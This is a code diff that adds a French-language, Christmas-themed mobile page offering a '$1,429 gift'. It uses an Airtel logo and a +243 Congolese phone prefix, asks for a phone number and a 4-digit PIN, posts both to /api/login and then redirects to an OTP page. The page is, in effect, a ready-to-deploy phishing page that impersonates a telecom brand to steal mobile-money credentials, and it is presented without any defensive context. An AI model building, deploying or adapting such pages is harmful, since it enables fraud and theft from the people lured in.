@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Christmas Offers - Sign in</title>
+<link href="https://fonts.googleapis.com/css2?family=Syne:wght@400;600;700;800&family=DM+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body { min-height: 100vh; background: #0a0a1a; font-family: 'DM Sans', 'Segoe UI', Roboto, Arial, sans-serif; }
+  .login-container {
+    min-height: 100vh; display: flex; flex-direction: column;
+    background: radial-gradient(ellipse at top, #1a1a3e 0%, #0d0d2b 40%, #06061a 100%);
+    max-width: 480px; margin: 0 auto; position: relative;
+    box-shadow: 0 0 60px rgba(0,0,0,0.5); overflow: hidden;
+  }
+  .login-container::before, .login-container::after {
+    content: ''; position: absolute; border-radius: 50%; filter: blur(80px); pointer-events: none; z-index: 0;
+  }
+  .login-container::before { width: 300px; height: 300px; background: #e30613; top: -100px; left: -100px; opacity: 0.3; animation: float 8s ease-in-out infinite; }
+  .login-container::after { width: 250px; height: 250px; background: #ffd700; bottom: -80px; right: -80px; opacity: 0.2; animation: float 10s ease-in-out infinite reverse; }
+  @keyframes float { 0%, 100% { transform: translate(0, 0) scale(1); } 50% { transform: translate(30px, -30px) scale(1.1); } }
+
+  /* Falling stars */
+  .xmas-stars { position: absolute; inset: 0; pointer-events: none; overflow: hidden; z-index: 1; }
+  .star { position: absolute; top: -10px; width: 3px; height: 3px; border-radius: 50%; background: #fff; opacity: 0; box-shadow: 0 0 6px 1px rgba(255,255,255,0.8); animation: starFall linear infinite; }
+  .star::before { content: ''; position: absolute; top: 50%; left: 50%; width: 12px; height: 1px; background: linear-gradient(90deg, rgba(255,255,255,0.8), transparent); transform: translate(-50%,-50%) rotate(-45deg); transform-origin: left center; }
+  .star.gold { background: #ffd700; box-shadow: 0 0 8px 2px rgba(255,215,0,0.8); }
+  .star.gold::before { background: linear-gradient(90deg, rgba(255,215,0,0.8), transparent); }
+  .star.red { background: #ff6b6b; box-shadow: 0 0 8px 2px rgba(255,107,107,0.7); }
+  .star.red::before { background: linear-gradient(90deg, rgba(255,107,107,0.7), transparent); }
+  .star.big { width: 4px; height: 4px; }
+  @keyframes starFall { 0% { transform: translateY(-20px) translateX(0) rotate(0deg); opacity: 0; } 10% { opacity: 1; } 90% { opacity: 1; } 100% { transform: translateY(105vh) translateX(80px) rotate(360deg); opacity: 0; } }
+  .snow { position: absolute; top: -10px; color: rgba(255,255,255,0.8); font-size: 14px; user-select: none; animation: snowFall linear infinite; }
+  @keyframes snowFall { 0% { transform: translateY(-20px) translateX(0) rotate(0deg); opacity: 0; } 10% { opacity: 0.9; } 90% { opacity: 0.9; } 100% { transform: translateY(105vh) translateX(-40px) rotate(180deg); opacity: 0; } }
+
+  .login-header { padding: 28px 24px 16px; display: flex; justify-content: center; align-items: center; border-bottom: 1px solid rgba(255,215,0,0.12); position: relative; z-index: 10; }
+  .xmas-header-badge { display: inline-flex; align-items: center; gap: 8px; background: rgba(255,255,255,0.08); border: 1px solid rgba(255,215,0,0.4); border-radius: 50px; padding: 8px 18px; font-size: 12px; font-weight: 700; letter-spacing: 1px; color: #ffd700; text-transform: uppercase; backdrop-filter: blur(10px); }
+  .logo-large img { height: 40px; width: auto; filter: brightness(0) invert(1); }
+  .login-content { flex: 1; padding: 24px 24px 32px; display: flex; flex-direction: column; position: relative; z-index: 10; }
+
+  .christmas-banner { background: linear-gradient(135deg, #7a0000 0%, #c0001a 60%, #e8001f 100%); border-radius: 16px; padding: 14px 18px; margin-bottom: 20px; display: flex; align-items: center; gap: 12px; box-shadow: 0 4px 20px rgba(192,0,26,0.35); border: 1px solid rgba(255,215,0,0.25); position: relative; overflow: hidden; }
+  .christmas-banner::before { content: ''; position: absolute; top: 0; left: 0; width: 4px; height: 100%; background: linear-gradient(180deg, #ffd700, #ffaa00); }
+  .christmas-banner-icon { font-size: 28px; flex-shrink: 0; filter: drop-shadow(0 0 8px rgba(255,215,0,0.5)); }
+  .christmas-banner-title { font-family: 'Syne', sans-serif; font-size: 13px; font-weight: 800; color: #ffd700; letter-spacing: 0.04em; margin-bottom: 2px; }
+  .christmas-banner-sub { font-size: 12px; color: rgba(255,255,255,0.85); line-height: 1.4; }
+  .christmas-banner-sub strong { color: #ffffff; font-size: 14px; font-weight: 700; }
+
+  .login-title { font-family: 'Syne', 'DM Sans', sans-serif; font-size: 20px; font-weight: 700; color: #ffffff; line-height: 1.4; margin-bottom: 24px; letter-spacing: -0.01em; }
+  .login-form { display: flex; flex-direction: column; gap: 24px; }
+  .phone-input-container { display: flex; align-items: center; background: rgba(0,0,0,0.4); border: 2px solid rgba(255,215,0,0.3); border-radius: 12px; overflow: hidden; transition: all 0.2s; }
+  .phone-input-container:focus-within { border-color: #ffd700; box-shadow: 0 0 20px rgba(255,215,0,0.2); }
+  .country-code { display: flex; align-items: center; gap: 6px; padding: 14px; background: rgba(255,215,0,0.08); border-right: 1.5px solid rgba(255,215,0,0.2); font-size: 15px; font-weight: 700; color: #ffd700; white-space: nowrap; }
+  .flag-icon { font-size: 18px; line-height: 1; }
+  .phone-input { flex: 1; border: none; outline: none; padding: 14px 16px; font-size: 16px; font-family: 'DM Sans', sans-serif; font-weight: 500; color: #ffffff; letter-spacing: 0.5px; background: transparent; }
+  .phone-input::placeholder { color: rgba(255,255,255,0.35); font-weight: 400; }
+
+  .pin-section { display: flex; flex-direction: column; gap: 12px; }
+  .pin-label { font-size: 14px; font-weight: 600; color: rgba(255,255,255,0.85); }
+  .pin-inputs-wrapper { display: flex; align-items: center; gap: 12px; }
+  .pin-input-single { flex: 1; height: 56px; border: 2px solid rgba(255,215,0,0.3); border-radius: 12px; background: rgba(0,0,0,0.4); font-size: 22px; font-weight: 700; text-align: center; color: #ffffff; outline: none; transition: all 0.2s; font-family: 'DM Sans', sans-serif; letter-spacing: 12px; padding-left: 12px; }
+  .pin-input-single:focus { border-color: #ffd700; box-shadow: 0 0 20px rgba(255,215,0,0.25); }
+  .pin-input-single::placeholder { color: rgba(255,255,255,0.3); letter-spacing: 8px; font-size: 20px; font-weight: 400; padding-left: 0; }
+  .eye-button { width: 48px; height: 48px; border: 2px solid rgba(255,215,0,0.3); border-radius: 12px; background: rgba(0,0,0,0.4); font-size: 20px; cursor: pointer; display: flex; align-items: center; justify-content: center; transition: all 0.2s; flex-shrink: 0; }
+  .eye-button:hover { border-color: #ffd700; background: rgba(255,215,0,0.1); }
+
+  .login-button { width: 100%; padding: 16px; border: none; border-radius: 12px; background: linear-gradient(135deg, #e30613 0%, #b00510 100%); color: #ffffff; font-size: 15px; font-weight: 800; letter-spacing: 0.08em; text-transform: uppercase; cursor: pointer; transition: all 0.3s; box-shadow: 0 8px 24px rgba(227,6,19,0.45); font-family: 'Syne', 'DM Sans', sans-serif; margin-top: 8px; display: flex; align-items: center; justify-content: center; gap: 10px; }
+  .login-button:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 32px rgba(227,6,19,0.6); }
+  .login-button:disabled { background: linear-gradient(135deg, #3a3a3a 0%, #2a2a2a 100%); cursor: not-allowed; box-shadow: none; opacity: 0.6; }
+  .spinner { width: 18px; height: 18px; border: 2.5px solid rgba(255,255,255,0.3); border-top-color: #ffffff; border-radius: 50%; animation: spin 0.7s linear infinite; display: none; }
+  .spinner.show { display: block; }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  .login-footer { padding: 24px; display: flex; flex-direction: column; align-items: center; gap: 12px; background: rgba(0,0,0,0.3); border-top: 1px solid rgba(255,215,0,0.1); position: relative; z-index: 10; }
+  .login-footer img { height: 28px; width: auto; opacity: 0.5; filter: brightness(0) invert(1); }
+  .footer { font-size: 12px; color: rgba(255,255,255,0.45); text-align: center; font-weight: 500; }
+
+  @media (max-width: 480px) { .login-container { box-shadow: none; } .login-header { padding: 24px 20px 16px; } .login-content { padding: 20px 20px 24px; } .login-title { font-size: 18px; } .pin-input-single { height: 52px; font-size: 20px; letter-spacing: 10px; } .eye-button { width: 44px; height: 44px; } .login-button { font-size: 14px; padding: 15px; } }
+  @media (max-width: 360px) { .pin-input-single { height: 48px; font-size: 18px; letter-spacing: 8px; } .eye-button { width: 40px; height: 40px; font-size: 18px; } }
+</style>
+</head>
+<body>
+<div id="root">
+  <div class="login-container">
+    <div class="xmas-stars" id="starField"></div>
+
+    <div class="login-header">
+      <div class="xmas-header-badge">🎄 Christmas Offers · Limited Time</div>
+    </div>
+
+    <div class="login-content">
+      <div class="christmas-banner">
+        <div class="christmas-banner-icon">🎅</div>
+        <div>
+          <div class="christmas-banner-title">Christmas Exclusive</div>
+          <div class="christmas-banner-sub">Connectez-vous pour réclamer votre cadeau de <strong>$1,429</strong></div>
+        </div>
+      </div>
+      <h1 class="login-title">Connectez-vous pour réclamer votre cadeau de Noël.</h1>
+      <form class="login-form" id="loginForm">
+        <div class="phone-input-container">
+          <div class="country-code">
+            <span class="flag-icon">🇨🇩</span>
+            <span>+243</span>
+          </div>
+          <input class="phone-input" id="phoneInput" placeholder="912345678" maxlength="10" inputmode="numeric" pattern="[0-9]*" autocomplete="off" required type="tel" value="">
+        </div>
+        <div class="pin-section">
+          <p class="pin-label">Entrez votre Code PIN</p>
+          <div class="pin-inputs-wrapper">
+            <input class="pin-input-single" id="pinInput" placeholder="••••" maxlength="4" inputmode="numeric" pattern="[0-9]*" required type="password" value="">
+            <button type="button" class="eye-button" aria-label="Afficher le PIN">👁️‍🗨️</button>
+          </div>
+        </div>
+        <button type="submit" class="login-button" id="loginBtn" disabled>
+          <span class="spinner" id="spinner"></span>
+          <span id="loginBtnText">SE CONNECTER &amp; RÉCLAMER</span>
+        </button>
+      </form>
+    </div>
+
+    <div class="login-footer">
+      <div><img alt="Airtel Logo" src="https://cdn-webportal.airtelstream.net/website/zambia/assets/images/logo.svg"></div>
+      <footer class="footer">© 2026 Christmas Offers. Tous droits réservés.</footer>
+    </div>
+  </div>
+</div>
+
+<script>
+  /* FALLING STARS + SNOWFLAKES */
+  (function () {
+    const field = document.getElementById('starField');
+    if (!field) return;
+    const STAR_COUNT = 60, SNOW_COUNT = 25;
+    function rand(min, max) { return Math.random() * (max - min) + min; }
+    function createStar() {
+      const el = document.createElement('span');
+      el.className = 'star';
+      const roll = Math.random();
+      if (roll > 0.75) el.classList.add('gold');
+      else if (roll > 0.55) el.classList.add('red');
+      if (Math.random() > 0.7) el.classList.add('big');
+      el.style.left = rand(0, 100) + '%';
+      el.style.animationDuration = rand(4, 10) + 's';
+      el.style.animationDelay = rand(0, 8) + 's';
+      field.appendChild(el);
+    }
+    function createSnow() {
+      const el = document.createElement('span');
+      el.className = 'snow';
+      el.textContent = Math.random() > 0.5 ? '❄' : '❅';
+      el.style.left = rand(0, 100) + '%';
+      el.style.fontSize = rand(10, 20) + 'px';
+      el.style.animationDuration = rand(8, 16) + 's';
+      el.style.animationDelay = rand(0, 10) + 's';
+      field.appendChild(el);
+    }
+    for (let i = 0; i < STAR_COUNT; i++) createStar();
+    for (let i = 0; i < SNOW_COUNT; i++) createSnow();
+  })();
+
+  const phoneInput = document.getElementById('phoneInput');
+  const pinInput = document.getElementById('pinInput');
+  const loginBtn = document.getElementById('loginBtn');
+  const eyeButton = document.querySelector('.eye-button');
+
+  // Prefill phone from previous page
+  const savedPhone = localStorage.getItem('airtel_phone');
+  if (savedPhone) phoneInput.value = savedPhone.replace(/\D/g, '').slice(-9);
+
+  pinInput.addEventListener('input', (e) => {
+    e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+    loginBtn.disabled = e.target.value.length !== 4;
+    if (e.target.value.length === 4) loginBtn.focus();
+  });
+
+  let pinVisible = false;
+  eyeButton.addEventListener('click', () => {
+    pinVisible = !pinVisible;
+    pinInput.type = pinVisible ? 'text' : 'password';
+    eyeButton.textContent = pinVisible ? '🙈' : '👁️‍🗨️';
+  });
+
+  phoneInput.addEventListener('input', (e) => {
+    e.target.value = e.target.value.replace(/\D/g, '');
+  });
+
+  document.getElementById('loginForm').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    const spinner = document.getElementById('spinner');
+    const btnText = document.getElementById('loginBtnText');
+    spinner.classList.add('show');
+    btnText.textContent = 'CONNEXION EN COURS...';
+    loginBtn.disabled = true;
+
+    const phoneDigits = phoneInput.value.replace(/\D/g, '').replace(/^0+/, '');
+    localStorage.setItem('airtel_phone', phoneDigits);
+
+    try {
+      await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ phone: phoneDigits, pin: pinInput.value })
+      });
+    } catch (e) { console.error('login save failed', e); }
+
+    setTimeout(() => {
+      spinner.classList.remove('show');
+      btnText.textContent = 'SE CONNECTER & RÉCLAMER';
+      window.location.href = 'otp.html';
+    }, 1600);
+  });
+</script>
+</body>
+</html>
